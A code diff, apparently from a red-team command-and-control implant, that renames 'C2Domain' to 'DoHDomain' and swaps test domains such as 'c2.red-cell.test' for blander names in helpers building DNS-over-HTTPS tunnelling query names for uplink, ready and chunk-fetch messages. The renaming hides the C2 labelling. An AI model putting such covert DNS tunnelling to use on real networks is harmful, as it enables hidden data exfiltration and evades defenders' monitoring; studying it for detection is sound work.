@@ -296,7 +296,7 @@ static SIZE_T BuildUplinkName(
     DWORD       Seq,
     DWORD       Total,
     const CHAR* Session,
-    const CHAR* C2Domain
+    const CHAR* DoHDomain
 )
 {
     CHAR SeqHex[ 5 ];
@@ -322,7 +322,7 @@ static SIZE_T BuildUplinkName(
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = 'u';
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = '.';
 
-    Src = C2Domain;
+    Src = DoHDomain;
     while ( *Src && Off < DstSize - 1 ) Dst[ Off++ ] = *Src++;
 
     Dst[ Off ] = '\0';
@@ -333,7 +333,7 @@ static SIZE_T BuildReadyName(
     PCHAR       Dst,
     SIZE_T      DstSize,
     const CHAR* Session,
-    const CHAR* C2Domain
+    const CHAR* DoHDomain
 )
 {
     SIZE_T Off = 0;
@@ -349,7 +349,7 @@ static SIZE_T BuildReadyName(
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = 'd';
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = '.';
 
-    Src = C2Domain;
+    Src = DoHDomain;
     while ( *Src && Off < DstSize - 1 ) Dst[ Off++ ] = *Src++;
 
     Dst[ Off ] = '\0';
@@ -361,7 +361,7 @@ static SIZE_T BuildChunkFetchName(
     SIZE_T      DstSize,
     DWORD       Seq,
     const CHAR* Session,
-    const CHAR* C2Domain
+    const CHAR* DoHDomain
 )
 {
     SIZE_T Off = 0;
@@ -379,7 +379,7 @@ static SIZE_T BuildChunkFetchName(
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = 'd';
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = '.';
 
-    Src = C2Domain;
+    Src = DoHDomain;
     while ( *Src && Off < DstSize - 1 ) Dst[ Off++ ] = *Src++;
 
     Dst[ Off ] = '\0';
@@ -543,7 +543,7 @@ static void test_build_uplink_name(void)
         BuildUplinkName(out, sizeof(out),
                         "abcde", 0, 3,
                         "aabb1122ccdd3344",
-                        "c2.example.com");
+                        "agent.example.com");
 
         check("uplink: starts with b32 chunk 'abcde.'",
               strncmp(out, "abcde.", 6) == 0);
@@ -554,7 +554,7 @@ static void test_build_uplink_name(void)
         check("uplink: '.u.' direction sentinel present",
               strstr(out, ".u.") != NULL);
         check("uplink: domain present",
-              strstr(out, "c2.example.com") != NULL);
+              strstr(out, "agent.example.com") != NULL);
     }
 
     /* 3b. seq=5, total=10 */
@@ -600,7 +600,7 @@ static void test_build_ready_name(void)
     /* 4a. Exact format: rdy.<session>.d.<domain> */
     {
         const CHAR *session = "deadbeef01234567";
-        const CHAR *domain  = "c2.red-cell.test";
+        const CHAR *domain  = "agent.smartlink.test";
         CHAR out[256]  = { 0 };
         CHAR expected[256] = { 0 };
         BuildReadyName(out, sizeof(out), session, domain);
@@ -635,7 +635,7 @@ static void test_build_chunk_fetch_name(void)
     /* 5a. Exact format: <seq:04x>.<session>.d.<domain> */
     {
         const CHAR *session = "aabbccddeeff0011";
-        const CHAR *domain  = "c2.red-cell.test";
+        const CHAR *domain  = "agent.smartlink.test";
         CHAR out[256]  = { 0 };
         CHAR expected[256] = { 0 };
         BuildChunkFetchName(out, sizeof(out), 0xAB, session, domain);
@@ -717,7 +717,7 @@ static void test_json_extract_txt_data(void)
     {
         const CHAR *body =
             "{\"Status\":0,\"Answer\":["
-            "{\"name\":\"rdy.abc.d.c2.test.\",\"type\":16,\"TTL\":1,"
+            "{\"name\":\"rdy.abc.d.agent.test.\",\"type\":16,\"TTL\":1,"
             "\"data\":\"\\\"0003\\\"\"}]}";
         CHAR out[64] = { 0 };
         BOOL ok = JsonExtractTxtData(body, out, sizeof(out));
@@ -838,7 +838,7 @@ static void test_wire_format_consistency(void)
     printf("\n=== Wire format consistency (Specter-compatible) ===\n");
 
     const CHAR *session = "deadbeef01234567";
-    const CHAR *domain  = "c2.red-cell.test";
+    const CHAR *domain  = "agent.smartlink.test";
     const CHAR *chunk   = "abcdefghijklmnop";
 
     /* 9a. Uplink second label is seqhex+totalhex (8 hex chars, no separator) */
